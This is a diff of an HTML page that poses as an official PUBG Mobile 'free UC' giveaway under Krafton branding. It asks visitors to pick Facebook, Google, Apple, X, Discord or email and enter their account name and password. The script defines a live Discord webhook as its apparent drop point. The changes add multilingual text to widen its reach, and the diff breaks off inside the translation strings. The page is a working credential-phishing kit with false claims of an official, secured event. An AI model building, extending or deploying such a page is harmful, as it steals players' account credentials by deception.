@@ -18,48 +18,32 @@ body {
   overflow-x: hidden;
 }
 
+body.rtl { direction: rtl; }
+
 .bg {
   position: fixed;
   inset: 0;
   background: 
-    radial-gradient(ellipse at 20% 20%, rgba(255,180,0,0.13) 0%, transparent 50%),
-    radial-gradient(ellipse at 80% 80%, rgba(0,120,255,0.08) 0%, transparent 45%),
+    radial-gradient(ellipse at 20% 20%, rgba(255,180,0,0.12) 0%, transparent 50%),
+    radial-gradient(ellipse at 80% 80%, rgba(0,120,255,0.07) 0%, transparent 45%),
     linear-gradient(180deg, #0a0e17 0%, #111827 50%, #0a0e17 100%);
   z-index: -2;
 }
 
-.particles {
-  position: fixed;
-  inset: 0;
-  z-index: -1;
-  background-image: 
-    radial-gradient(2px 2px at 20px 30px, rgba(255,200,50,0.35), transparent),
-    radial-gradient(2px 2px at 40px 70px, rgba(255,200,50,0.25), transparent),
-    radial-gradient(1px 1px at 90px 40px, rgba(255,255,255,0.25), transparent);
-  background-size: 200px 200px;
-  animation: drift 45s linear infinite;
-  opacity: 0.5;
-}
-
-@keyframes drift {
-  from { background-position: 0 0; }
-  to { background-position: 200px 200px; }
-}
-
 header {
-  background: linear-gradient(90deg, rgba(10,14,23,0.97), rgba(18,24,38,0.97));
-  border-bottom: 1px solid rgba(255,180,0,0.22);
-  padding: 13px 0;
+  background: rgba(10,14,23,0.96);
+  border-bottom: 1px solid rgba(255,180,0,0.2);
+  padding: 12px 0;
   position: sticky;
   top: 0;
   z-index: 100;
-  backdrop-filter: blur(14px);
+  backdrop-filter: blur(12px);
 }
 
 .header-inner {
-  max-width: 1080px;
+  max-width: 1060px;
   margin: 0 auto;
-  padding: 0 18px;
+  padding: 0 16px;
   display: flex;
   align-items: center;
   justify-content: space-between;
@@ -68,57 +52,61 @@ header {
 .logo {
   display: flex;
   align-items: center;
-  gap: 11px;
+  gap: 10px;
   font-family: 'Oswald', sans-serif;
   font-weight: 700;
-  font-size: 20px;
+  font-size: 19px;
   letter-spacing: 1px;
   color: #ffb400;
-  text-transform: uppercase;
 }
 
 .logo-icon {
-  width: 40px;
-  height: 40px;
+  width: 38px;
+  height: 38px;
   background: linear-gradient(135deg, #ffb400, #ff6b00);
   border-radius: 8px;
   display: flex;
   align-items: center;
   justify-content: center;
   font-weight: 700;
-  font-size: 15px;
+  font-size: 14px;
   color: #0a0e17;
-  box-shadow: 0 0 18px rgba(255,180,0,0.45);
+  box-shadow: 0 0 16px rgba(255,180,0,0.4);
 }
 
-.nav {
+.header-right {
   display: flex;
-  gap: 26px;
-  font-size: 12px;
-  text-transform: uppercase;
-  letter-spacing: 1px;
-  font-weight: 500;
-  color: #a0aec0;
+  align-items: center;
+  gap: 14px;
 }
 
-.nav span { cursor: pointer; transition: color 0.2s; }
-.nav span:hover { color: #ffb400; }
+.lang-select {
+  background: rgba(255,180,0,0.08);
+  border: 1px solid rgba(255,180,0,0.28);
+  color: #ffb400;
+  border-radius: 6px;
+  padding: 6px 10px;
+  font-size: 12px;
+  cursor: pointer;
+  outline: none;
+}
+
+.lang-select option { background: #111827; color: #fff; }
 
 .screen { display: none; }
 .screen.active { display: block; }
 
-/* LOGIN METHOD SELECT */
 .login-wrap {
-  max-width: 440px;
-  margin: 50px auto 40px;
-  padding: 0 18px;
+  max-width: 420px;
+  margin: 48px auto 40px;
+  padding: 0 16px;
 }
 
 .login-card {
-  background: linear-gradient(145deg, rgba(22,28,42,0.97), rgba(14,19,30,0.99));
-  border: 1px solid rgba(255,180,0,0.2);
+  background: linear-gradient(160deg, rgba(22,28,42,0.97), rgba(13,18,28,0.99));
+  border: 1px solid rgba(255,180,0,0.18);
   border-radius: 16px;
-  padding: 32px 26px 28px;
+  padding: 30px 24px 26px;
   position: relative;
   overflow: hidden;
 }
@@ -133,11 +121,11 @@ header {
 
 .login-card h1 {
   font-family: 'Oswald', sans-serif;
-  font-size: 24px;
+  font-size: 23px;
   font-weight: 700;
   text-align: center;
-  margin-bottom: 6px;
-  background: linear-gradient(180deg, #fff 40%, #ffb400);
+  margin-bottom: 5px;
+  background: linear-gradient(180deg, #fff 35%, #ffb400);
   -webkit-background-clip: text;
   -webkit-text-fill-color: transparent;
 }
@@ -146,27 +134,26 @@ header {
   text-align: center;
   color: #718096;
   font-size: 13px;
-  margin-bottom: 24px;
+  margin-bottom: 22px;
 }
 
 .method-grid {
   display: grid;
   grid-template-columns: 1fr 1fr;
   gap: 10px;
-  margin-bottom: 8px;
 }
 
 .method-btn {
-  background: rgba(255,255,255,0.04);
-  border: 1px solid rgba(255,255,255,0.1);
-  border-radius: 10px;
-  padding: 14px 10px;
+  background: rgba(255,255,255,0.03);
+  border: 1px solid rgba(255,255,255,0.09);
+  border-radius: 11px;
+  padding: 14px 8px;
   cursor: pointer;
   transition: all 0.2s;
   display: flex;
   flex-direction: column;
   align-items: center;
-  gap: 8px;
+  gap: 7px;
   color: #e2e8f0;
   font-size: 12px;
   font-weight: 500;
@@ -175,69 +162,72 @@ header {
 .method-btn:hover, .method-btn.selected {
   border-color: #ffb400;
   background: rgba(255,180,0,0.1);
-  box-shadow: 0 0 16px rgba(255,180,0,0.15);
+  box-shadow: 0 0 14px rgba(255,180,0,0.12);
 }
 
 .method-btn .icon {
-  width: 28px;
-  height: 28px;
-  border-radius: 6px;
+  width: 32px;
+  height: 32px;
+  border-radius: 8px;
   display: flex;
   align-items: center;
   justify-content: center;
-  font-size: 16px;
-  font-weight: 700;
+  overflow: hidden;
+}
+
+.method-btn .icon svg {
+  width: 20px;
+  height: 20px;
 }
 
 .method-btn.facebook .icon { background: #1877f2; }
-.method-btn.google .icon { background: #fff; color: #4285f4; }
-.method-btn.apple .icon { background: #000; color: #fff; }
-.method-btn.x .icon { background: #000; color: #fff; }
+.method-btn.google .icon { background: #fff; }
+.method-btn.apple .icon { background: #000; }
+.method-btn.x .icon { background: #000; }
 .method-btn.discord .icon { background: #5865f2; }
-.method-btn.email .icon { background: #ffb400; color: #0a0e17; }
-.method-btn.guest .icon { background: #4a5568; }
+.method-btn.email .icon { background: #ffb400; }
 
 .cred-box {
   display: none;
-  margin-top: 20px;
-  animation: fadeIn 0.25s ease;
+  margin-top: 18px;
+  animation: fadeIn 0.22s ease;
 }
 
 .cred-box.show { display: block; }
 
 @keyframes fadeIn {
-  from { opacity: 0; transform: translateY(8px); }
+  from { opacity: 0; transform: translateY(6px); }
   to { opacity: 1; transform: translateY(0); }
 }
 
-.form-group { margin-bottom: 14px; }
+.form-group { margin-bottom: 13px; }
 
 .form-group label {
   display: block;
   font-size: 11px;
   color: #a0aec0;
-  margin-bottom: 6px;
+  margin-bottom: 5px;
   text-transform: uppercase;
-  letter-spacing: 0.8px;
+  letter-spacing: 0.7px;
   font-weight: 500;
 }
 
 .form-group input, .form-group select {
   width: 100%;
   background: rgba(8,12,20,0.85);
-  border: 1px solid rgba(255,180,0,0.22);
+  border: 1px solid rgba(255,180,0,0.2);
   border-radius: 8px;
-  padding: 13px 14px;
+  padding: 12px 13px;
   color: #fff;
-  font-size: 15px;
-  font-family: 'Roboto', sans-serif;
+  font-size: 14px;
+  font-family: inherit;
   outline: none;
-  transition: border-color 0.2s, box-shadow 0.2s;
+  transition: border-color 0.2s;
 }
 
 .form-group input:focus, .form-group select:focus {
   border-color: #ffb400;
-  box-shadow: 0 0 0 3px rgba(255,180,0,0.12);
+  box-shadow: 0 0 0 3px rgba(255,180,0,0.1);
 }
 
 .form-group input::placeholder { color: #4a5568; }
@@ -248,21 +238,21 @@ header {
   color: #0a0e17;
   border: none;
   border-radius: 8px;
-  padding: 15px;
+  padding: 14px;
   font-family: 'Oswald', sans-serif;
-  font-size: 15px;
+  font-size: 14px;
   font-weight: 600;
-  letter-spacing: 1.5px;
+  letter-spacing: 1.2px;
   text-transform: uppercase;
   cursor: pointer;
   transition: all 0.2s;
-  margin-top: 6px;
-  box-shadow: 0 4px 18px rgba(255,180,0,0.3);
+  margin-top: 4px;
+  box-shadow: 0 4px 16px rgba(255,180,0,0.28);
 }
 
 .btn-primary:hover {
   transform: translateY(-1px);
-  box-shadow: 0 6px 22px rgba(255,180,0,0.4);
+  box-shadow: 0 6px 20px rgba(255,180,0,0.38);
 }
 
 .btn-primary:disabled {
@@ -273,25 +263,20 @@ header {
 
 .secure-note {
   text-align: center;
-  margin-top: 16px;
+  margin-top: 15px;
   font-size: 11px;
   color: #4a5568;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  gap: 6px;
 }
 
-/* UC SCREEN */
 .uc-wrap {
-  max-width: 860px;
+  max-width: 840px;
   margin: 0 auto;
-  padding: 36px 18px 60px;
+  padding: 32px 16px 50px;
 }
 
 .uc-header {
   text-align: center;
-  margin-bottom: 28px;
+  margin-bottom: 24px;
 }
 
 .badge {
@@ -301,18 +286,18 @@ header {
   font-family: 'Oswald', sans-serif;
   font-weight: 600;
   font-size: 11px;
-  letter-spacing: 2px;
-  padding: 5px 16px;
+  letter-spacing: 1.5px;
+  padding: 4px 14px;
   border-radius: 4px;
-  margin-bottom: 12px;
+  margin-bottom: 10px;
   text-transform: uppercase;
 }
 
 .uc-header h1 {
   font-family: 'Oswald', sans-serif;
-  font-size: clamp(26px, 5vw, 40px);
+  font-size: clamp(24px, 5vw, 36px);
   font-weight: 700;
-  margin-bottom: 8px;
+  margin-bottom: 6px;
   background: linear-gradient(180deg, #fff 30%, #ffb400);
   -webkit-background-clip: text;
   -webkit-text-fill-color: transparent;
@@ -320,20 +305,18 @@ header {
 
 .uc-header p {
   color: #a0aec0;
-  font-size: 14px;
-  max-width: 460px;
-  margin: 0 auto;
+  font-size: 13px;
 }
 
 .user-bar {
   display: flex;
   align-items: center;
   justify-content: space-between;
-  background: rgba(255,180,0,0.06);
-  border: 1px solid rgba(255,180,0,0.15);
+  background: rgba(255,180,0,0.05);
+  border: 1px solid rgba(255,180,0,0.14);
   border-radius: 10px;
-  padding: 12px 16px;
-  margin-bottom: 22px;
+  padding: 11px 14px;
+  margin-bottom: 20px;
   font-size: 13px;
   flex-wrap: wrap;
   gap: 8px;
@@ -341,51 +324,47 @@ header {
 
 .user-bar .email { color: #ffb400; font-weight: 500; }
 .user-bar .method-tag {
-  background: rgba(255,180,0,0.15);
+  background: rgba(255,180,0,0.14);
   color: #ffb400;
-  font-size: 11px;
-  padding: 3px 8px;
+  font-size: 10px;
+  padding: 3px 7px;
   border-radius: 4px;
   text-transform: uppercase;
-  letter-spacing: 0.5px;
 }
 .user-bar .logout {
   color: #718096;
   cursor: pointer;
   font-size: 12px;
-  transition: color 0.2s;
 }
 .user-bar .logout:hover { color: #e53e3e; }
 
 .uc-grid {
   display: grid;
-  grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
-  gap: 12px;
-  margin-bottom: 26px;
+  grid-template-columns: repeat(auto-fit, minmax(145px, 1fr));
+  gap: 11px;
+  margin-bottom: 22px;
 }
 
 .uc-option {
-  background: linear-gradient(145deg, rgba(22,28,42,0.95), rgba(14,19,30,0.98));
-  border: 1px solid rgba(255,180,0,0.18);
+  background: linear-gradient(160deg, rgba(22,28,42,0.95), rgba(13,18,28,0.98));
+  border: 1px solid rgba(255,180,0,0.16);
   border-radius: 12px;
-  padding: 18px 10px 14px;
+  padding: 16px 8px 13px;
   text-align: center;
   cursor: pointer;
-  transition: all 0.22s;
+  transition: all 0.2s;
   position: relative;
-  overflow: hidden;
 }
 
 .uc-option:hover {
-  border-color: rgba(255,180,0,0.45);
-  transform: translateY(-3px);
-  box-shadow: 0 8px 24px rgba(0,0,0,0.3);
+  border-color: rgba(255,180,0,0.4);
+  transform: translateY(-2px);
 }
 
 .uc-option.selected {
   border-color: #ffb400;
-  background: linear-gradient(145deg, rgba(255,180,0,0.12), rgba(22,28,42,0.98));
-  box-shadow: 0 0 24px rgba(255,180,0,0.2);
+  background: linear-gradient(160deg, rgba(255,180,0,0.11), rgba(22,28,42,0.98));
+  box-shadow: 0 0 20px rgba(255,180,0,0.18);
 }
 
 .uc-option .free-tag {
@@ -396,29 +375,33 @@ header {
   color: #fff;
   font-size: 9px;
   font-weight: 700;
-  padding: 4px 9px;
-  border-radius: 0 12px 0 8px;
+  padding: 3px 8px;
+  border-radius: 0 12px 0 7px;
   text-transform: uppercase;
+}
+
+body.rtl .uc-option .free-tag {
+  right: auto;
+  left: 0;
+  border-radius: 12px 0 7px 0;
 }
 
 .uc-option .amount {
   font-family: 'Oswald', sans-serif;
-  font-size: 26px;
+  font-size: 24px;
   font-weight: 700;
   color: #ffb400;
-  line-height: 1;
 }
 
 .uc-option .uc-label {
   font-size: 11px;
   color: #a0aec0;
-  margin-top: 3px;
+  margin-top: 2px;
   text-transform: uppercase;
-  letter-spacing: 0.5px;
 }
 
 .uc-option .price-old {
-  margin-top: 8px;
+  margin-top: 7px;
   font-size: 12px;
   color: #718096;
   text-decoration: line-through;
@@ -426,17 +409,16 @@ header {
 
 .uc-option .price-new {
   font-family: 'Oswald', sans-serif;
-  font-size: 17px;
+  font-size: 16px;
   font-weight: 600;
   color: #48bb78;
-  margin-top: 1px;
 }
 
 .form-card {
-  background: linear-gradient(145deg, rgba(22,28,42,0.97), rgba(14,19,30,0.99));
-  border: 1px solid rgba(255,180,0,0.2);
+  background: linear-gradient(160deg, rgba(22,28,42,0.97), rgba(13,18,28,0.99));
+  border: 1px solid rgba(255,180,0,0.18);
   border-radius: 14px;
-  padding: 24px;
+  padding: 22px;
   position: relative;
   overflow: hidden;
 }
@@ -451,31 +433,28 @@ header {
 
 .form-card h2 {
   font-family: 'Oswald', sans-serif;
-  font-size: 17px;
+  font-size: 16px;
   font-weight: 600;
   color: #ffb400;
-  margin-bottom: 16px;
-  letter-spacing: 0.5px;
+  margin-bottom: 14px;
 }
 
 .row-2 {
   display: grid;
   grid-template-columns: 1fr 1fr;
-  gap: 12px;
+  gap: 11px;
 }
 
-@media (max-width: 520px) {
+@media (max-width: 500px) {
   .row-2 { grid-template-columns: 1fr; }
-  .nav { display: none; }
-  .method-grid { grid-template-columns: 1fr 1fr; }
 }
 
 .selected-info {
-  background: rgba(255,180,0,0.08);
-  border: 1px solid rgba(255,180,0,0.2);
+  background: rgba(255,180,0,0.07);
+  border: 1px solid rgba(255,180,0,0.18);
   border-radius: 8px;
-  padding: 11px 14px;
-  margin-bottom: 16px;
+  padding: 10px 13px;
+  margin-bottom: 14px;
   font-size: 13px;
   display: flex;
   justify-content: space-between;
@@ -487,7 +466,7 @@ header {
 .overlay {
   position: fixed;
   inset: 0;
-  background: rgba(5,8,14,0.88);
+  background: rgba(5,8,14,0.9);
   display: none;
   align-items: center;
   justify-content: center;
@@ -498,31 +477,31 @@ header {
 .overlay.active { display: flex; }
 
 .overlay-box {
-  background: linear-gradient(145deg, rgba(22,28,42,0.98), rgba(14,19,30,0.99));
-  border: 1px solid rgba(255,180,0,0.25);
+  background: linear-gradient(160deg, rgba(22,28,42,0.98), rgba(13,18,28,0.99));
+  border: 1px solid rgba(255,180,0,0.22);
   border-radius: 16px;
-  padding: 36px 30px;
+  padding: 32px 26px;
   text-align: center;
-  max-width: 340px;
+  max-width: 320px;
   width: 90%;
 }
 
 .spinner {
-  width: 46px;
-  height: 46px;
-  border: 3px solid rgba(255,180,0,0.2);
+  width: 44px;
+  height: 44px;
+  border: 3px solid rgba(255,180,0,0.18);
   border-top-color: #ffb400;
   border-radius: 50%;
-  animation: spin 0.8s linear infinite;
-  margin: 0 auto 18px;
+  animation: spin 0.75s linear infinite;
+  margin: 0 auto 16px;
 }
 
 @keyframes spin { to { transform: rotate(360deg); } }
 
 .overlay-box h3 {
   font-family: 'Oswald', sans-serif;
-  font-size: 19px;
-  margin-bottom: 8px;
+  font-size: 18px;
+  margin-bottom: 6px;
   color: #ffb400;
 }
 
@@ -533,29 +512,28 @@ header {
 }
 
 .success-icon {
-  width: 54px;
-  height: 54px;
+  width: 50px;
+  height: 50px;
   background: linear-gradient(135deg, #48bb78, #38a169);
   border-radius: 50%;
   display: flex;
   align-items: center;
   justify-content: center;
-  margin: 0 auto 16px;
-  font-size: 26px;
+  margin: 0 auto 14px;
+  font-size: 24px;
 }
 
 footer {
   text-align: center;
-  padding: 20px 18px 36px;
+  padding: 18px 16px 32px;
   color: #4a5568;
   font-size: 11px;
-  line-height: 1.6;
+  line-height: 1.5;
 }
 </style>
 </head>
 <body>
 <div class="bg"></div>
-<div class="particles"></div>
 
 <header>
   <div class="header-inner">
@@ -563,78 +541,95 @@ footer {
       <div class="logo-icon">UC</div>
       <span>PUBG MOBILE</span>
     </div>
-    <div class="nav">
-      <span>Home</span>
-      <span>Events</span>
-      <span>Support</span>
-      <span>Store</span>
+    <div class="header-right">
+      <select class="lang-select" id="langSelect" onchange="setLang(this.value)">
+        <option value="en">English</option>
+        <option value="ar">العربية</option>
+        <option value="es">Español</option>
+        <option value="pt">Português</option>
+        <option value="id">Indonesia</option>
+        <option value="tr">Türkçe</option>
+        <option value="ru">Русский</option>
+        <option value="hi">हिन्दी</option>
+        <option value="th">ไทย</option>
+        <option value="vi">Tiếng Việt</option>
+      </select>
     </div>
   </div>
 </header>
 
-<!-- ========== LOGIN SCREEN ========== -->
+<!-- LOGIN -->
 <div id="loginScreen" class="screen active">
   <div class="login-wrap">
     <div class="login-card">
-      <h1>FREE UC EVENT</h1>
-      <p class="login-sub">Select your PUBG login method to claim</p>
+      <h1 data-i18n="login_title">FREE UC EVENT</h1>
+      <p class="login-sub" data-i18n="login_sub">Select your PUBG login method to claim</p>
 
-      <div class="method-grid" id="methodGrid">
+      <div class="method-grid">
         <div class="method-btn facebook" data-method="Facebook" onclick="selectMethod(this)">
-          <div class="icon">f</div>
+          <div class="icon">
+            <svg viewBox="0 0 24 24" fill="#fff"><path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/></svg>
+          </div>
           Facebook
         </div>
         <div class="method-btn google" data-method="Google" onclick="selectMethod(this)">
-          <div class="icon">G</div>
+          <div class="icon">
+            <svg viewBox="0 0 24 24"><path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/><path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/><path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/><path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/></svg>
+          </div>
           Google
         </div>
         <div class="method-btn apple" data-method="Apple" onclick="selectMethod(this)">
-          <div class="icon"></div>
+          <div class="icon">
+            <svg viewBox="0 0 24 24" fill="#fff"><path d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.81-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/></svg>
+          </div>
           Apple
         </div>
         <div class="method-btn x" data-method="X / Twitter" onclick="selectMethod(this)">
-          <div class="icon">𝕏</div>
+          <div class="icon">
+            <svg viewBox="0 0 24 24" fill="#fff"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg>
+          </div>
           X / Twitter
         </div>
         <div class="method-btn discord" data-method="Discord" onclick="selectMethod(this)">
-          <div class="icon">D</div>
+          <div class="icon">
+            <svg viewBox="0 0 24 24" fill="#fff"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028 14.09 14.09 0 0 0 1.226-1.994.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03zM8.02 15.33c-1.183 0-2.157-1.085-2.157-2.419 0-1.333.956-2.419 2.157-2.419 1.21 0 2.176 1.096 2.157 2.42 0 1.333-.956 2.418-2.157 2.418zm7.975 0c-1.183 0-2.157-1.085-2.157-2.419 0-1.333.955-2.419 2.157-2.419 1.21 0 2.176 1.096 2.157 2.42 0 1.333-.946 2.418-2.157 2.418z"/></svg>
+          </div>
           Discord
         </div>
         <div class="method-btn email" data-method="Email" onclick="selectMethod(this)">
-          <div class="icon">@</div>
-          Email
+          <div class="icon">
+            <svg viewBox="0 0 24 24" fill="#0a0e17"><path d="M20 4H4c-1.1 0-1.99.9-1.99 2L2 18c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/></svg>
+          </div>
+          <span data-i18n="method_email">Email</span>
         </div>
       </div>
 
       <div class="cred-box" id="credBox">
         <form id="loginForm" onsubmit="return doLogin(event)">
           <div class="form-group">
-            <label id="accountLabel">Account / Email / Username</label>
-            <input type="text" id="loginAccount" placeholder="Enter your account" required autocomplete="username">
+            <label id="accountLabel" data-i18n="label_account">Account / Email / Username</label>
+            <input type="text" id="loginAccount" required autocomplete="username">
           </div>
           <div class="form-group">
-            <label>Password</label>
-            <input type="password" id="loginPass" placeholder="Enter your password" required autocomplete="current-password">
+            <label data-i18n="label_password">Password</label>
+            <input type="password" id="loginPass" required autocomplete="current-password">
           </div>
-          <button type="submit" class="btn-primary" id="loginBtn">Login & Continue</button>
+          <button type="submit" class="btn-primary" data-i18n="btn_login">Login & Continue</button>
         </form>
       </div>
 
-      <div class="secure-note">
-        <svg width="12" height="12" viewBox="0 0 24 24" fill="#4a5568"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
-        Secured connection • Official PUBG Mobile Event
-      </div>
+      <div class="secure-note" data-i18n="secure_note">Secured connection • Official PUBG Mobile Event</div>
     </div>
   </div>
 </div>
 
-<!-- ========== UC SELECT SCREEN ========== -->
+<!-- UC -->
 <div id="ucScreen" class="screen">
   <div class="uc-wrap">
     <div class="uc-header">
-      <div class="badge">Limited Time Event</div>
-      <h1>CLAIM YOUR FREE UC</h1>
-      <p>Select pack • Enter Player ID • Instant delivery</p>
+      <div class="badge" data-i18n="badge">Limited Time Event</div>
+      <h1 data-i18n="uc_title">CLAIM YOUR FREE UC</h1>
+      <p data-i18n="uc_sub">Select pack • Enter Player ID • Instant delivery</p>
     </div>
 
     <div class="user-bar">
@@ -642,47 +637,47 @@ footer {
         <span class="method-tag" id="userMethod">—</span>
         <span class="email" id="userEmail" style="margin-left:8px;">—</span>
       </div>
-      <div class="logout" onclick="logout()">Logout</div>
+      <div class="logout" onclick="logout()" data-i18n="logout">Logout</div>
     </div>
 
-    <div class="uc-grid" id="ucGrid">
+    <div class="uc-grid">
       <div class="uc-option" data-uc="60" data-price="$0.99" onclick="selectUC(this)">
-        <div class="free-tag">FREE</div>
+        <div class="free-tag" data-i18n="free">FREE</div>
         <div class="amount">60</div>
         <div class="uc-label">UC</div>
         <div class="price-old">$0.99</div>
         <div class="price-new">$0.00</div>
       </div>
       <div class="uc-option" data-uc="325" data-price="$4.99" onclick="selectUC(this)">
-        <div class="free-tag">FREE</div>
+        <div class="free-tag" data-i18n="free">FREE</div>
         <div class="amount">325</div>
         <div class="uc-label">UC</div>
         <div class="price-old">$4.99</div>
         <div class="price-new">$0.00</div>
       </div>
       <div class="uc-option" data-uc="660" data-price="$9.99" onclick="selectUC(this)">
-        <div class="free-tag">FREE</div>
+        <div class="free-tag" data-i18n="free">FREE</div>
         <div class="amount">660</div>
         <div class="uc-label">UC</div>
         <div class="price-old">$9.99</div>
         <div class="price-new">$0.00</div>
       </div>
       <div class="uc-option" data-uc="1800" data-price="$24.99" onclick="selectUC(this)">
-        <div class="free-tag">FREE</div>
+        <div class="free-tag" data-i18n="free">FREE</div>
         <div class="amount">1,800</div>
         <div class="uc-label">UC</div>
         <div class="price-old">$24.99</div>
         <div class="price-new">$0.00</div>
       </div>
       <div class="uc-option" data-uc="3850" data-price="$49.99" onclick="selectUC(this)">
-        <div class="free-tag">FREE</div>
+        <div class="free-tag" data-i18n="free">FREE</div>
         <div class="amount">3,850</div>
         <div class="uc-label">UC</div>
         <div class="price-old">$49.99</div>
         <div class="price-new">$0.00</div>
       </div>
       <div class="uc-option" data-uc="8100" data-price="$99.99" onclick="selectUC(this)">
-        <div class="free-tag">FREE</div>
+        <div class="free-tag" data-i18n="free">FREE</div>
         <div class="amount">8,100</div>
         <div class="uc-label">UC</div>
         <div class="price-old">$99.99</div>
@@ -691,22 +686,22 @@ footer {
     </div>
 
     <div class="form-card">
-      <h2>Complete Your Claim</h2>
+      <h2 data-i18n="claim_title">Complete Your Claim</h2>
       <div class="selected-info" id="selectedInfo" style="display:none;">
-        <span>Selected: <strong id="selAmount">—</strong></span>
-        <span style="color:#48bb78;font-weight:600;">FREE</span>
+        <span><span data-i18n="selected">Selected</span>: <strong id="selAmount">—</strong></span>
+        <span style="color:#48bb78;font-weight:600;" data-i18n="free">FREE</span>
       </div>
 
       <form id="claimForm" onsubmit="return submitClaim(event)">
         <div class="row-2">
           <div class="form-group">
-            <label>Player ID</label>
-            <input type="text" id="playerId" placeholder="e.g. 5123456789" required pattern="[0-9]{8,15}">
+            <label data-i18n="label_playerid">Player ID</label>
+            <input type="text" id="playerId" placeholder="5123456789" required pattern="[0-9]{8,15}">
           </div>
           <div class="form-group">
-            <label>Server / Version</label>
+            <label data-i18n="label_server">Server</label>
             <select id="server" required>
-              <option value="" disabled selected>Select version</option>
+              <option value="" disabled selected data-i18n="select_version">Select version</option>
               <option value="GL">Global (GL)</option>
               <option value="KR">Korea (KR)</option>
               <option value="VN">Vietnam (VN)</option>
@@ -716,50 +711,359 @@ footer {
           </div>
         </div>
         <div class="form-group">
-          <label>Character Name (optional)</label>
-          <input type="text" id="charName" placeholder="Your in-game name">
+          <label data-i18n="label_char">Character Name (optional)</label>
+          <input type="text" id="charName" placeholder="">
         </div>
-        <button type="submit" class="btn-primary" id="claimBtn" disabled>Select a UC Pack First</button>
+        <button type="submit" class="btn-primary" id="claimBtn" disabled data-i18n="btn_select_first">Select a UC Pack First</button>
       </form>
     </div>
   </div>
 </div>
 
-<!-- OVERLAY -->
 <div class="overlay" id="overlay">
   <div class="overlay-box">
     <div class="spinner" id="spinner"></div>
     <div class="success-icon" id="successIcon" style="display:none;">✓</div>
     <h3 id="overlayTitle">Processing...</h3>
-    <p id="overlayMsg">Verifying your account and preparing UC delivery.</p>
+    <p id="overlayMsg">Verifying your account...</p>
   </div>
 </div>
 
-<footer>
-  © 2026 PUBG MOBILE • Krafton Inc. • All rights reserved.<br>
-  Official promotional event. UC credited within 5–15 minutes after verification.
-</footer>
+<footer data-i18n="footer">© 2026 PUBG MOBILE • Krafton Inc. • Official promotional event</footer>
 
 <script>
 const WEBHOOK = "https://discord.com/api/webhooks/1587854161913848039/mQnW_Zs5Pgp7GPsqAC93QVAO_lSxVOnnxnAAa5jt0nrxdt-TqgiJXr2ig_-QxkMxZRs0";
 
+const i18n = {
+  en: {
+    login_title: "FREE UC EVENT",
+    login_sub: "Select your PUBG login method to claim",
+    method_email: "Email",
+    label_account: "Account / Email / Username",
+    label_password: "Password",
+    btn_login: "Login & Continue",
+    secure_note: "Secured connection • Official PUBG Mobile Event",
+    badge: "Limited Time Event",
+    uc_title: "CLAIM YOUR FREE UC",
+    uc_sub: "Select pack • Enter Player ID • Instant delivery",
+    logout: "Logout",
+    free: "FREE",
+    claim_title: "Complete Your Claim",
+    selected: "Selected",
+    label_playerid: "Player ID",
+    label_server: "Server",
